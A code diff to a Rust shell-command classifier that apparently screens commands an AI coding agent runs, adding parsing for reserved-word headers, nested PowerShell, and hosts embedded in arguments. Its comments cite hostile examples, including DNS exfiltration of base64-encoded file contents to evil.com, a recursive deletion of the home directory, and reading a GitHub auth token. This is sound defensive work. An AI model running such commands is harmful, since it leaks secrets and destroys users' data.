@@ -3,17 +3,20 @@
 mod atoms;
 mod fetch;
 mod filters;
+mod headers;
 mod locals;
 mod payload;
 mod piped;
 mod pipelines;
 mod recover;
-mod simple;
+mod wrapped;
 mod wrappers;
+
+pub(super) use wrapped::classify_wrapped;
 
 use super::tables::{
     ENV_BUILTINS, FILESYSTEM_QUERIES, HOST_PROGRAMS, MAKES, NO_CONTENT_WRITES, PACKAGE_RUNNERS,
-    RESERVED_CLOSERS, RESERVED_PREFIXES, SHELLS, SOURCE_BUILTINS, WRITE_ALL_PATHS, inline_flags,
+    RESERVED_CLOSERS, SHELLS, SOURCE_BUILTINS, WRITE_ALL_PATHS, inline_flags,
 };
 use super::tokens::{
     assignment_name, flag_payload, flag_payload_index, for_variable, program_name, strip_at,
@@ -22,16 +25,17 @@ use super::tokens::{
 use super::{ClassifyError, MAX_DEPTH, ShellContext, Sink};
 use super::{
     copy, cwd, database, decoders, embedded, extract, git, in_place, invocation, kills, mailbox,
-    make, operands, options, text, wsl,
+    make, operands, options, process_env, text, wsl,
 };
 use crate::action::AtomicAction;
 use crate::host;
 use crate::lexer::{self, Operator, Token, Word};
 use crate::paths;
 use atoms::{push_command, push_env_set, push_kill_substituted};
+use headers::{command_start, push_aliases};
 use piped::Piped;
 use recover::lex_like_bash;
-use simple::{SimpleCommand, restore_env_words};
+use wrappers::restore_env_words;
 pub(super) use wrappers::wrapped_command;
 
 /// A simple command, or the opening or closing parenthesis of a subshell.
@@ -40,6 +44,43 @@ enum Item {
     Command(SimpleCommand),
     Open,
     Close,
+}
+
+/// One simple command: words (assignments + argv), its redirection targets and
+/// its stdin data.
+#[derive(Debug, Default, Clone)]
+struct SimpleCommand {
+    words: Vec<Word>,
+    reads: Vec<String>,
+    writes: Vec<String>,
+    /// `<<<` here-strings and unquoted here-document bodies: expanded by the shell.
+    stdin: Vec<Word>,
+    /// Here-document bodies with a quoted delimiter: taken literally.
+    literal_stdin: Vec<String>,
+    /// Data the previous command of a pipe passes on (`piped.rs`).
+    piped: Vec<Piped>,
+    /// The words of the command this one pipes into, when there is one.
+    consumer: Option<Vec<String>>,
+    /// For a command a wrapper runs: each of `words` as the wrapping command
+    /// wrote it, quoting and substitutions included. The outer shell expands
+    /// them once; program pins and the text a nested shell runs as its
+    /// program read them from here.
+    outer_words: Vec<Word>,
+}
+
+impl SimpleCommand {
+    fn is_empty(&self) -> bool {
+        self.words.is_empty()
+            && self.reads.is_empty()
+            && self.writes.is_empty()
+            && self.stdin.is_empty()
+            && self.literal_stdin.is_empty()
+    }
+
+    fn stdin_texts(&self) -> impl Iterator<Item = &str> {
+        let expanded = self.stdin.iter().map(|w| w.text.as_str());
+        expanded.chain(self.literal_stdin.iter().map(String::as_str))
+    }
 }
 
 /// The names Codex applies a patch under when a shell command runs it.
@@ -54,9 +95,9 @@ pub(super) fn classify_into(
     classify_with_tail(command, None, None, ctx, sink, depth)
 }
 
-/// `env -S` parses its string but passes its remaining argv through unchanged.
-/// The quoted tail in `command` has exactly these words: keep their expansion
-/// metadata after lexing instead of turning an unknown runtime value literal.
+/// `command` whose last words are `tail` re-quoted (`env -S`): those words
+/// keep their quoting and substitutions as written, so a value only the
+/// running shell knows does not read as literal text once lexed again.
 fn classify_with_tail(
     command: &str,
     tail: Option<&[Word]>,
@@ -219,13 +260,9 @@ fn classify_as_written(
         sink.redirect_write(ctx, w)?;
     }
 
-    // `do git log`, `if cat x; then`: the command after a reserved word is the
-    // one that runs; `done`, `fi`, `}` alone run nothing.
-    let mut idx = cmd
-        .words
-        .iter()
-        .take_while(|w| !w.quoted && RESERVED_PREFIXES.contains(&w.text.as_str()))
-        .count();
+    // `do git log`, `if cat x; then`, `function f { gh auth token`: the command
+    // after the reserved words is the one that runs; `done`, `fi`, `}` alone run nothing.
+    let mut idx = command_start(&cmd.words);
     if let [only] = &cmd.words[idx..]
         && !only.quoted
         && RESERVED_CLOSERS.contains(&only.text.as_str())
@@ -274,6 +311,7 @@ fn classify_as_written(
     sink.refuse_dot_dirs(program);
     super::programs::note(cmd.source_word(idx), ctx, sink)?;
     super::push::note(&argv, program, ctx, sink);
+    super::installs::locked::note(&argv, program, ctx, sink);
     super::executes::note(&argv, program, &cmd.reads, ctx, sink);
     super::installs::note(&argv, program, sink)?;
     let substituted = cmd.substitutions_of_last(argv.len());
@@ -282,8 +320,10 @@ fn classify_as_written(
     let substitution = in_place::substitution(&argv, program);
     push_command(cmd, &argv, program, substitution, ctx, sink)?;
     push_kill_substituted(program, words, sink)?;
-    kills::note(&argv, program, sink)?;
+    kills::note(&argv, program, words, sink)?;
+    process_env::note(&argv, program, sink)?;
     wsl::note(&argv, ctx, sink)?;
+    push_aliases(&argv, program, ctx, sink, depth)?;
 
     if ENV_BUILTINS.contains(&program) {
         for word in &words[1..] {
@@ -327,10 +367,7 @@ fn classify_as_written(
     text_operands.data.extend(substitution);
     text_operands
         .data
-        .extend(options::fd_pattern(&argv, program).or(options::grep_pattern(&argv, program)));
-    text_operands
-        .data
-        .extend(options::find_command_words(&argv, program));
+        .extend(options::data_words(&argv, program));
     // the program `python3 -c CODE` or `perl -e CODE` runs is text, not a file
     // (`payload.rs` scans it below)
     text_operands
@@ -344,6 +381,9 @@ fn classify_as_written(
     for code in embedded::commands(&argv, program, &text_operands.data) {
         classify_into(&code, ctx, sink, depth + 1)?;
     }
+    // `powershell -c 'Remove-Item -Recurse ~'`: the line it runs is read as
+    // PowerShell too (ADR-116)
+    super::powershell::nested(&argv, ctx, sink, depth);
 
     if MAKES.contains(&program) {
         return make::classify(&argv, ctx, sink, depth);
@@ -374,7 +414,7 @@ fn classify_as_written(
         let runs_from_stdin = run.reads_stdin && run.code.is_empty();
         super::executes::shell_files(run.script, runs_from_stdin, &cmd.reads, ctx, sink);
         for code in run.code.into_iter().chain(stdin_code) {
-            pipelines::classify_shell_code(code, program, ctx, sink, depth)?;
+            options::shell_code(code, program, ctx, sink, depth)?;
         }
         if let Some(script) = run.script {
             sink.read(ctx, script)?;
@@ -406,11 +446,11 @@ fn classify_as_written(
         && substitution.is_none()
         && let Some(payload) = flag_payload(&argv, flags)
     {
-        payload::scan_payload(payload, program, ctx, sink)?;
+        payload::scan_payload(payload, program, ctx, sink, depth)?;
     }
     if inline.is_some() {
         for text in cmd.stdin_texts() {
-            payload::scan_payload(text, program, ctx, sink)?;
+            payload::scan_payload(text, program, ctx, sink, depth)?;
         }
     }
     options::classify(
@@ -421,38 +461,6 @@ fn classify_as_written(
         sink,
         depth,
     )
-}
-
-/// Classify a wrapper's inner argv (`sudo rm …` → `rm …`) as its own command.
-///
-/// `outer` holds the original words aligned with `inner`, so executable pins
-/// see their real expansion metadata and a nested shell still runs the text
-/// of outer substitutions. Words made up from `xargs` input have no source.
-pub(super) fn classify_wrapped(
-    inner: &[String],
-    outer: &[Word],
-    ctx: &ShellContext<'_>,
-    sink: &mut Sink,
-    depth: u8,
-) -> Result<(), ClassifyError> {
-    if depth >= MAX_DEPTH {
-        return Err(ClassifyError::TooDeep);
-    }
-    // The wrapping command already recorded the variables these words expand,
-    // with their quoting; the inner words carry none, so they are not rescanned.
-    let cmd = SimpleCommand {
-        words: inner
-            .iter()
-            .map(|t| Word {
-                text: t.clone(),
-                literal: std::iter::once(0..t.len()).collect(),
-                ..Word::default()
-            })
-            .collect(),
-        outer_words: outer.to_vec(),
-        ..SimpleCommand::default()
-    };
-    classify_simple(&cmd, ctx, sink, depth + 1)
 }
 
 fn classify_arguments(
@@ -475,6 +483,7 @@ fn classify_arguments(
         HOST_PROGRAMS.contains(&program) || (program == "git" && git::names_hosts(argv));
     // a curl or wget request that sends nothing is a fetch (ADR-035)
     let fetch_only = fetch::sends_nothing(argv, program, words, sink);
+    super::lookups::push(program, argv, words, sink)?;
 
     for (i, (tok, word)) in argv.iter().zip(words).enumerate() {
         // `[ -n "$X" ]` tells whether `X` has a value and shows nothing of it
@@ -523,13 +532,15 @@ fn classify_arguments(
             // or an argument of a program that names hosts (`curl 'evil.com'`).
             // Without a scheme and outside such a program, the word only looks like
             // one (`check_runs.0.id`, ADR-025).
-            sink.push(if fetch_only && fetch::fetchable_host(&host) {
-                AtomicAction::Fetch { host }
-            } else if tok.contains("://") || names_hosts {
-                AtomicAction::Net { host }
-            } else {
-                AtomicAction::NetWord { host }
-            })?;
+            for host in fetch::with_embedded(host, tok) {
+                sink.push(if fetch_only && fetch::fetchable_host(&host) {
+                    AtomicAction::Fetch { host }
+                } else if tok.contains("://") || names_hosts {
+                    AtomicAction::Net { host }
+                } else {
+                    AtomicAction::NetWord { host }
+                })?;
+            }
             continue;
         } else if names_hosts && let Some(host) = host::of_built_argument(program, tok) {
             // `dig $(cat x | base64).evil.com`: a name built at run time still
